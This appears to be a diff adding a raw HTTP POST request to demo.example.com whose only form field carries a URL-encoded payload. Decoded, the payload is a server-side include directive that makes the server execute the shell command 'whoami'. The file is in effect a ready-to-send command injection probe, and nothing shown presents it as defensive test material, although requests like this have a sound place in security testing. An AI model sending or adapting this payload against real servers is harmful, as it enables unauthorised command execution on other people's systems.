@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 85
+Connection: close
+
+cmd=%3C%21%2D%2D%20%23%65%78%65%63%20%63%6D%64%3D%22%77%68%6F%61%6D%69%22%20%2D%2D%3E
